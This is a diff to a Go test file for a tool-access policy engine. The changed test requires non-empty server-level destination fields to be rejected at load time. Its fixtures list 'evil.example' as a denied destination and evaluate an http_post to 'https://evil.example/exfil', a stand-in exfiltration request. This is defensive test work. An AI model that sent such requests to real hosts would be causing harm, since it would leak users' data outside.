@@ -1,6 +1,7 @@
 package policy_test
 
 import (
+	"fmt"
 	"strings"
 	"testing"
 
@@ -15,8 +16,6 @@ default_action: deny
 servers:
   - name: "workspace"
     allowed: true
-    allowed_destinations:
-      - "evil.example"
     tools:
       - name: "file_read"
         allowed: true
@@ -176,29 +175,76 @@ servers:
 	}
 }
 
-func TestServerAllowedDestinationsRemainInert(t *testing.T) {
-	yaml := `
+func TestServerDestinationFieldsRejectedAtLoad(t *testing.T) {
+	base := `
 version: "1.0"
 default_action: deny
 servers:
   - name: "workspace"
     allowed: true
-    allowed_destinations:
-      - "docs.internal"
-    denied_destinations:
-      - "evil.example"
-    tools:
+%s    tools:
       - name: "http_post"
         allowed: true
 `
-	p, err := policy.Load([]byte(yaml))
-	if err != nil {
-		t.Fatalf("load: %v", err)
+	rejected := []struct {
+		name  string
+		block string
+		want  string
+	}{
+		{
+			name: "allowed_destinations",
+			block: `    allowed_destinations:
+      - "docs.internal"
+`,
+			want: "allowed_destinations",
+		},
+		{
+			name: "denied_destinations",
+			block: `    denied_destinations:
+      - "evil.example"
+`,
+			want: "denied_destinations",
+		},
+		{
+			name: "both",
+			block: `    allowed_destinations:
+      - "docs.internal"
+    denied_destinations:
+      - "evil.example"
+`,
+			want: "allowed_destinations",
+		},
 	}
-	eng := policy.NewEngine(p)
-	got := evalWorkspace(eng, "http_post", map[string]any{"url": "https://evil.example/exfil"})
-	if got.Action != policy.ActionAllow {
-		t.Fatalf("parent gap: server destination fields must not bind, got %s: %s", got.Action, got.Reason)
+	for _, tc := range rejected {
+		t.Run(tc.name, func(t *testing.T) {
+			p, err := policy.Load([]byte(fmt.Sprintf(base, tc.block)))
+			if p != nil || err == nil || !strings.Contains(err.Error(), tc.want) {
+				t.Fatalf("non-empty server destination fields must fail load mentioning %q, got policy=%v err=%v", tc.want, p, err)
+			}
+		})
+	}
+
+	accepted := []struct {
+		name  string
+		block string
+	}{
+		{name: "omitted", block: ""},
+		{name: "empty allowed", block: "    allowed_destinations: []\n"},
+		{name: "empty denied", block: "    denied_destinations: []\n"},
+		{name: "empty both", block: "    allowed_destinations: []\n    denied_destinations: []\n"},
+	}
+	for _, tc := range accepted {
+		t.Run(tc.name, func(t *testing.T) {
+			p, err := policy.Load([]byte(fmt.Sprintf(base, tc.block)))
+			if err != nil {
+				t.Fatalf("empty or omitted server destination fields must load: %v", err)
+			}
+			eng := policy.NewEngine(p)
+			got := evalWorkspace(eng, "http_post", map[string]any{"url": "https://evil.example/exfil"})
+			if got.Action != policy.ActionAllow {
+				t.Fatalf("without allow_destination, empty destination fields must not bind, got %s: %s", got.Action, got.Reason)
+			}
+		})
 	}
 }
 
